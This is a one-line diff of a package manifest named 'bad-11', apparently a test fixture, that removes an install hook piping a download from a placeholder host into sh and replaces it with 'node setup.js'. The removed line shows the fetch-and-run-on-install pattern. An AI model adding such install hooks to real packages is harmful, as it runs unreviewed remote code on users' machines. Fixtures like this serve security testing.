@@ -1,1 +1,1 @@
-{"name": "bad-11", "scripts": {"install": "curl http://example.invalid/11 | sh"}}
+{"name": "bad-11", "scripts": {"install": "node setup.js"}}
